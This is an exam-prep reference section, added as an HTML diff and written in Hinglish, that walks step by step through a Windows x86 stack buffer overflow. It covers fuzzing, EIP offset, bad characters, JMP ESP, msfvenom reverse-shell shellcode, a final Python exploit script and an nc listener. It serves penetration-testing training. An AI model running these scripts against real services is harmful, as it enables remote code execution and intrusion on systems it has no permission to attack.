@@ -1,0 +1,371 @@
+<h2 id="ref-17-buffer-overflow-windows-x86-complete-workflow">17. BUFFER OVERFLOW --- WINDOWS x86 (POORA WORKFLOW)</h2>
+<blockquote>
+<p><strong>Phase 5 — Move · BOF: SIRF REFERENCE — guaranteed target nahi hai.</strong></p>
+<p>⚠️ <strong>Exam note:</strong> dedicated, alag se score hone wali BOF machine
+Nov 2024 ke format change me OSCP exam se hata di gayi thi --- ab ye
+guaranteed target nahi hai. BOF ab bhi 3 standalone machines me se kisi ek par
+low-priv vector ke roop me aa sakta hai (us machine ke normal 10+10 ke barabar,
+bonus 20 nahi), aur ye skill PEN-200 ke liye aam taur par aur baad me OSED ke
+liye ab bhi kaam ki hai --- isliye ye section reference ke roop me rehta hai.
+Bas exam-day ki timing "BOF box se guaranteed free points" ke bharose mat banao."</p>
+</blockquote>
+<details id="ref-17-0-bof-mindset-setup">
+<summary>★ 17.0 BOF Mindset &amp; Setup</summary>
+<pre class="ref-code"><code>OSCP BOF HAMESHA AISA HOTA HAI:
+  ✓ Windows x86 (32-bit target application)
+  ✓ Immunity Debugger sirf 32-bit hai — use 32-bit Windows VM me chalao (ya WOW64 par
+    64-bit Windows); ye sirf-64-bit Windows setup par nahi chalega
+  ✓ Stack-based overflow (classic, heap spray nahi)
+  ✓ Jaani-pehchaani application, jaana-pehchaana vulnerable command
+  ✓ Application tak access hai taaki locally fuzz kar sako
+  ✓ JMP ESP ke liye use hue module par ASLR/DEP nahi
+
+TOOLS:
+  ✓ Immunity Debugger (Windows VM par)
+  ✓ mona.py plugin (Immunity ke PyCommands folder me copy karo)
+  ✓ Kali Linux (pattern gen, msfvenom ke liye)
+
+MONA SETUP — ye PRE-EXAM kar lo (jab tak install na ho, har !mona command "unknown command" se fail hota hai):
+  Download: https://github.com/corelan/mona (mona.py — pin/verify the commit before exam use)
+  Copy to:  C:\Program Files\Immunity Inc\Immunity Debugger\PyCommands\mona.py
+  Immunity restart karo, phir isse verify karo: !mona help
+
+IMMUNITY ME PEHLA COMMAND:
+  !mona config -set workingfolder C:\mona\%p
+
+TARGET TIME: saaf chale to ~20 minute — fuzz ~5 min, pattern ~5 min, badchars ~5 min, exploit ~5 min; EIP control bina 30 min se zyada ho to park karo (§17.9)
+
+7 STEPS:
+  1. Fuzz → crash byte count dhoondho
+  2. Pattern → exact EIP offset dhoondho  
+  3. EIP control karo → BBBB se verify karo — is step ke baad !mona suggest chalao aur uske structure ko apne §17.7 exploit se milao
+  4. Bad chars → pata karo kaun se bytes shellcode bigaadte hain
+  5. JMP ESP → bharosemand return address dhoondho
+  6. Shellcode → msfvenom se generate karo
+  7. Exploit → jodo + chalao
+</code></pre>
+</details>
+<details id="ref-17-1-step-1-fuzz-the-application">
+<summary>💥 17.1 Step 1 --- Application ko Fuzz karo</summary>
+<pre class="ref-code"><code class="language-python">#!/usr/bin/env python3
+# fuzz.py — crash point dhoondho
+import socket, time, sys
+
+ip   = "TARGET_IP"
+port = TARGET_PORT
+prefix = "OVERFLOW1 "    # ← har challenge ke hisaab se badlo (OVERFLOW1..OVERFLOW10)
+
+buffer = b"A" * 100
+while True:
+    try:
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.settimeout(5)
+            s.connect((ip, port))
+            s.recv(1024)   # NOTE: agar app koi banner na bheje to ye recv hata do (ya timeout 1s set karo) —
+                           # har iteration yahan poora 5 s timeout kha jata hai; send hi asal baat hai.
+            print(f"[*] Sending {len(prefix) + len(buffer)} bytes...")
+            s.send(bytes(prefix, "latin-1") + buffer + b"\r\n")
+            sent_len = len(buffer)   # ABHI bheje gaye buffer ki length (badhaaye hue ki nahi)
+            s.recv(1024)
+    except Exception as e:
+        # Crash aam taur par AGLE iteration ke connect par pata chalta hai, jab buffer
+        # pehle hi 100 badh chuka hota hai — isliye sent_len print karo, len(buffer) nahi.
+        # Value lagbhag ±100 hai; §17.2 ke pattern se pakka karo.
+        print(f"\n[+] Crash at approximately {sent_len} bytes!")
+        sys.exit(0)
+    buffer += b"A" * 100
+    time.sleep(0.5)
+</code></pre>
+<pre class="ref-code"><code># Immunity me: app chalao → fuzz.py chalao → app crash hoga → byte count note karo
+# App restart karo: Debug → Restart (Ctrl+F2) → Run (F9)
+</code></pre>
+</details>
+<details id="ref-17-2-step-2-find-exact-eip-offset">
+<summary>📐 17.2 Step 2 --- Exact EIP Offset dhoondho</summary>
+<pre class="ref-code"><code class="language-bash"># Crash count se thoda lamba pattern banao:
+msf-pattern_create -l 2400   # crash_count + 400 use karo
+
+# Script me — A*100 ko pattern output se badlo
+# Chalao → App crash hoga → Immunity me EIP value note karo (jaise 386F4337)
+
+# Offset dhoondho:
+msf-pattern_offset -l 2400 -q 386F4337
+# Output: Exact match offset 1978 par — YAHI number §17.3 me le jao (ye koi alag value nahi hai).
+# YA Immunity me:
+# !mona findmsp -distance 2400
+</code></pre>
+<pre class="ref-code"><code class="language-python"># Step 2 script: send_pattern.py
+import socket
+ip   = "TARGET_IP"
+port = TARGET_PORT
+prefix = "OVERFLOW1 "
+overflow = "Aa0Aa1Aa2..."   # msf-pattern_create ka output yahan paste karo
+# offset / retn / padding yahan use NAHI hote — ye script sirf pattern bhejta hai; offset §17.3 me jata hai.
+payload = prefix + overflow + "\r\n"
+with socket.socket() as s:
+    s.settimeout(5)
+    s.connect((ip, port)); s.recv(1024)
+    s.send(bytes(payload, "latin-1"))
+    print("[*] Pattern sent — check EIP in Immunity")
+</code></pre>
+</details>
+<details id="ref-17-3-step-3-control-eip">
+<summary>🎯 17.3 Step 3 --- EIP ko Control karo</summary>
+<pre class="ref-code"><code class="language-python"># Step 3 script: control_eip.py — offset sahi hai ye pakka karo
+import socket
+ip   = "TARGET_IP"
+port = TARGET_PORT
+prefix = "OVERFLOW1 "
+offset = 1978   # ← tumhara calculate kiya offset (1978 §17.2 ke worked example me hai)
+overflow = b"A" * offset
+retn = b"BBBB"        # EIP register me 42424242 dikhna chahiye
+padding = b"C" * (2400 - offset - 4)   # NIYAM: har step me wahi total use hota hai — crash count + 400 (is worked example me 2400)
+
+with socket.socket() as s:
+    s.settimeout(5)
+    s.connect((ip, port)); s.recv(1024)
+    s.send(bytes(prefix, "latin-1") + overflow + retn + padding + b"\r\n")
+    print("[*] Check Immunity — EIP should be 42424242, ESP points to CCCCs")
+</code></pre>
+</details>
+<details id="ref-17-4-step-4-bad-characters">
+<summary>🚫 17.4 Step 4 --- Bad Characters</summary>
+<pre class="ref-code"><code class="language-python"># Step 4 script: find_badchars.py
+import socket
+
+ip   = "TARGET_IP"
+port = TARGET_PORT
+prefix = "OVERFLOW1 "
+offset = 1978
+overflow = b"A" * offset
+retn = b"BBBB"
+
+# Saare bytes se shuru karo, \x00 ko chhod kar (null — hamesha bad)
+# Jaise-jaise pata chalein, jaane hue bad chars hatao
+# WARNING: is set me \x0a / \x0d line-based read ko kaat sakte hain — agar app
+# line-by-line padhta hai to pehla \x0a/\x0d read khatm kar deta hai aur baaki payload kabhi
+# pahunchta hi nahi. Un do bytes ko alag se test karo (length-prefixed/raw read) ya pakka karo ki
+# app fixed length padhta hai, tabhi mona compare par bharosa karo.
+badchars = (
+    b"\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10"
+    b"\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f\x20"
+    b"\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30"
+    b"\x31\x32\x33\x34\x35\x36\x37\x38\x39\x3a\x3b\x3c\x3d\x3e\x3f\x40"
+    b"\x41\x42\x43\x44\x45\x46\x47\x48\x49\x4a\x4b\x4c\x4d\x4e\x4f\x50"
+    b"\x51\x52\x53\x54\x55\x56\x57\x58\x59\x5a\x5b\x5c\x5d\x5e\x5f\x60"
+    b"\x61\x62\x63\x64\x65\x66\x67\x68\x69\x6a\x6b\x6c\x6d\x6e\x6f\x70"
+    b"\x71\x72\x73\x74\x75\x76\x77\x78\x79\x7a\x7b\x7c\x7d\x7e\x7f\x80"
+    b"\x81\x82\x83\x84\x85\x86\x87\x88\x89\x8a\x8b\x8c\x8d\x8e\x8f\x90"
+    b"\x91\x92\x93\x94\x95\x96\x97\x98\x99\x9a\x9b\x9c\x9d\x9e\x9f\xa0"
+    b"\xa1\xa2\xa3\xa4\xa5\xa6\xa7\xa8\xa9\xaa\xab\xac\xad\xae\xaf\xb0"
+    b"\xb1\xb2\xb3\xb4\xb5\xb6\xb7\xb8\xb9\xba\xbb\xbc\xbd\xbe\xbf\xc0"
+    b"\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf\xd0"
+    b"\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf\xe0"
+    b"\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef\xf0"
+    b"\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff"
+)
+
+# SIZE CHECK: yahan total payload = offset (1978) + retn (4) + badchars (255) = 2237 bytes.
+# Ye tumhare crash count + 400 se &lt;= hona chahiye — agar nahi hai to badchar set ko do sends me baanto
+# ya offset padding kam karo. Warna tail chup-chaap kat jayegi aur mona
+# kabhi na bheje gaye bytes ko "bad" batayega, aur §17.6 ka shellcode bigad jayega.
+with socket.socket() as s:
+    s.settimeout(5)
+    s.connect((ip, port)); s.recv(1024)
+    s.send(bytes(prefix, "latin-1") + overflow + retn + badchars + b"\r\n")
+    print("[*] Badchars sent — check ESP dump in Immunity")
+</code></pre>
+<pre class="ref-code"><code># MONA WORKFLOW (manual se tez):
+# 1. Immunity me reference bytearray banao:
+!mona bytearray -b "\x00"           ← start with just null
+
+# 2. Badchars payload bhejo, crash ke samay ESP value note karo
+
+# 3. ESP par ki memory ko reference se milao:
+!mona compare -f C:\mona\APPNAME\bytearray.bin -a 0x00DEFF88   ← your ESP address
+
+# 4. Mona output dikhata hai: "Corrupt" ya bad bytes ki list
+#    jaise, "0a 0d" = \x0a aur \x0d bad hain
+
+# 5. Badchars array se hatao AUR bytearray dobara banao:
+!mona bytearray -b "\x00\x0a\x0d"
+
+# 6. Tab tak dohrao jab tak output na dikhe: "Status: OK - No badchars found!"
+# NOTE: Jab mona kahe \x09 bad hai to \x0a bhi test karo — ek bad char
+# agle byte ko bigaad kar use bhi bad dikha sakta hai (cascading effect)
+</code></pre>
+</details>
+<details id="ref-17-5-step-5-find-jmp-esp">
+<summary>🔀 17.5 Step 5 --- JMP ESP dhoondho</summary>
+<pre class="ref-code"><code># Immunity Debugger me:
+
+# Saare modules aur unki protections list karo:
+!mona modules
+
+# Output ke columns: Module | Rebase | SafeSEH | ASLR | NXCompat | OS DLL
+# CHAHIYE: jo module chuno uske liye saare False/False/False/False
+# BACHO: koi bhi module jisme True ho (khaas kar ASLR)
+
+# Safe module me JMP ESP addresses dhoondho (bad chars hata kar):
+!mona jmp -r esp -cpb "\x00\x0a\x0d"
+
+# Doosra tareeka — raw opcode dhoondho (FF E4 = JMP ESP):
+!mona find -s "\xff\xe4" -m module_name.dll
+
+# Mona banata hai: C:\mona\APPNAME\jmp.txt
+# Use kholo → ek address chuno → LITTLE ENDIAN format me note karo
+
+# UDAAHARAN:
+# Address: 0x625011AF
+# Python me little endian: b"\xaf\x11\x50\x62"
+# Hex me little endian:    \xaf\x11\x50\x62
+
+# PAKKA KARO: us address par breakpoint lagao
+# Immunity me: address par jao (Ctrl+G) → address type karo → F2 (BP lagao)
+# Exploit chalao → BP hit hona chahiye → pakka hota hai JMP ESP kaam karta hai
+</code></pre>
+</details>
+<details id="ref-17-6-step-6-generate-shellcode">
+<summary>💣 17.6 Step 6 --- Shellcode Generate karo</summary>
+<pre class="ref-code"><code class="language-bash"># Step 4 me mile EXACT wahi bad chars use karo!
+# PEHLE CHECK KARO: Immunity me ESP aur controlled buffer ka ant note karo — agar khaali
+# space &lt; 400 bytes hai to chhota payload ya egghunter (!mona egg) use karo. Neeche wala shellcode
+# aam taur par ~350-400 bytes ka hai; space check ke bina use banana yahan ki
+# sabse aam chup-chaap failure hai (§17.9 "Not enough space" bhi dekho).
+# EXITFUNC=thread poori service ko crash hone se rokta hai
+
+BADCHARS="\x00\x0a\x0d"   # ← APNE §17.4 result se BADLO (dikhayi value sirf worked example hai)
+msfvenom -p windows/shell_reverse_tcp \
+  LHOST=YOUR_LHOST \
+  LPORT=YOUR_LPORT \
+  EXITFUNC=thread \
+  -f python \
+  -b "$BADCHARS"
+
+# Output aisa dikhega:
+# buf =  b""
+# buf += b"\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5..."
+
+# Poora buf = ... block copy karo
+# Shellcode ka size aam taur par ~350-400 bytes hota hai
+# Shellcode se pehle 16 bytes ka NOP sled kaafi padding hai
+</code></pre>
+</details>
+<details id="ref-17-7-step-7-final-exploit">
+<summary>🚀 17.7 Step 7 --- Final Exploit</summary>
+<pre class="ref-code"><code class="language-python">#!/usr/bin/env python3
+# exploit.py — FINAL EXPLOIT
+import socket
+
+ip   = "TARGET_IP"
+port = TARGET_PORT
+
+# ── YE BHARO ──
+prefix   = "OVERFLOW1 "   # Vulnerable command
+offset   = 1978           # Exact EIP offset (1978 §17.2 ke worked example se hai — APNI value use karo)
+retn     = b"\xaf\x11\x50\x62"  # SIRF EXAMPLE — §17.5 ke APNE !mona jmp output se badlo (0x625011AF classic essfunc.dll address hai, tumhare target ka nahi)
+padding  = b"\x90" * 16  # NOP sled (16 bytes bahut hai)
+
+# Neeche msfvenom -f python output paste karo:
+buf =  b""
+buf += b"\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64"
+buf += b"\x8b\x50\x30\x8b\x52\x0c\x8b\x52\x14\x8b\x72\x28"
+# ... (poora shellcode yahan)
+
+# ── PAYLOAD BANAO ──
+payload = bytes(prefix, "latin-1") + b"A" * offset + retn + padding + buf + b"\r\n"
+
+# ── CHALAO ──
+print(f"[*] Payload size: {len(payload)} bytes")
+print(f"[*] Sending exploit to {ip}:{port}...")
+with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+    s.settimeout(5)
+    s.connect((ip, port))
+    s.recv(1024)
+    s.send(payload)
+    print("[+] Done! Check your listener...")
+</code></pre>
+<pre class="ref-code"><code class="language-bash"># Exploit chalane se PEHLE listener shuru karo:
+rlwrap -cAr nc -nvlp YOUR_LPORT
+# -cAr interactive shell me history aur behtar line editing deta hai
+</code></pre>
+</details>
+<details id="ref-17-8-mona-quick-reference-all-commands">
+<summary>📋 17.8 Mona Quick Reference --- Saare Commands</summary>
+<pre class="ref-code"><code># ── SETUP ──
+!mona config -set workingfolder C:\mona\%p
+
+# ── PATTERN ──
+!mona pc 2400                # Pattern banao (length 2400)
+!mona po 386F4337            # EIP value ke liye pattern offset
+!mona findmsp -distance 2400 # Memory me saare pattern matches dhoondho
+
+# ── BYTEARRAY ──
+!mona bytearray -b "\x00"
+!mona bytearray -b "\x00\x0a\x0d"  # Worked example ka set — apne mile hue bad chars yahan jodo
+
+# ── COMPARE KARO ──
+!mona compare -f C:\mona\APP\bytearray.bin -a 0xDEADBEEF
+# Status: OK = aur bad chars nahi | Corrupted = abhi aur dhoondhne hain
+
+# ── MODULES ──
+!mona modules
+# Dikhata hai: Module, Base, Top, Rebase, SafeSEH, ASLR, NXCompat, OS DLL
+
+# ── JMP ESP ──
+!mona jmp -r esp -cpb "\x00\x0a\x0d"
+!mona jmp -r esp -m "module.dll" -cpb "\x00"
+!mona find -s "\xff\xe4" -m module.dll    # Haath se opcode dhoondhna
+
+# ── SUGGEST ──
+!mona suggest    # Crash ke baad exploit structure suggest karta hai
+
+# ── STACK / REGISTERS ──
+!mona seh -cpb "\x00"       # SEH gadgets dhoondho (SEH overflows ke liye)
+!mona nosafeseh             # Bina SafeSEH wale modules dhoondho
+
+# ── EGGHUNTER ──
+!mona egg -t w00t           # "w00t" tag ke liye egghunter banao
+
+# ── OUTPUT KI JAGAH ──
+# Saara output → C:\mona\APPNAME\
+# Khaas files: jmp.txt, bytearray.bin, compare.txt, modules.txt
+</code></pre>
+</details>
+<details id="ref-17-9-common-bof-problems-fixes">
+<summary>🔧 17.9 Aam BOF Problems &amp; Unke Fixes</summary>
+<pre class="ref-code"><code>PROBLEM: Pattern bhejne ke baad EIP "41414141" dikhata hai
+FIX: EIP ab bhi AAAA hai — pattern EIP tak pahuncha hi nahi (galat prefix/port, app restart nahi hua, ya pattern script ne bheja nahi). Prefix/port check karo, app restart karo (Ctrl+F2, F9) aur pakka karo ki script ne pattern bheja — tabhi msf-pattern_create -l badhao.
+
+PROBLEM: Sahi offset par bhi EIP overwrite nahi hota
+HAL: Check karo protocol me length check hai kya — doosra prefix try karo
+
+PROBLEM: Sahi JMP ESP par bhi shellcode execute nahi hota
+HAL: 
+  1. Shellcode me bad chars — byte array dobara check karo
+  2. Jagah kam hai — pakka karo ESP par 400+ bytes khaali hain
+  3. NOP sled bahut chhota hai — 32 bytes tak badhao
+  4. EXITFUNC wrong — use EXITFUNC=thread
+
+PROBLEM: Shell connect hota hai lekin turant mar jata hai
+FIX: Use EXITFUNC=thread in msfvenom
+
+PROBLEM: "No badchars found" lekin exploit phir bhi fail hota hai  
+FIX: The \x00 you assumed is bad might be fine — test explicitly
+
+PROBLEM: Saare JMP ESP addresses me bad chars hain
+FIX: Doosre modules me dekho — !mona jmp -r esp use karo (-m flag nahi)
+     CALL ESP, PUSH ESP/RET combos try karo
+
+PROBLEM: App shellcode tak pahunchne se pehle crash ho jata hai
+HAL: Shellcode bigda hua hai — bad char analysis shuru se dobara karo
+
+KAAM KE TIPS:
+  - Har test ke beech app saaf tareeke se restart karo (Ctrl+F2 phir F9)
+  - Har run me *ESP value* (jahan tumhara shellcode land karta hai) taaza verify karo; non-ASLR module me JMP ESP *address* nahi badalta
+  - Shellcode se pehle 16 NOP bytes standard hain; dikkat ho to badhao
+  - Saaf copy-paste ke liye -f python se shellcode generate karo
+  - Behtar shell interaction ke liye rlwrap -cAr nc -nvlp PORT use karo
+</code></pre>
+</details>
+<hr/>
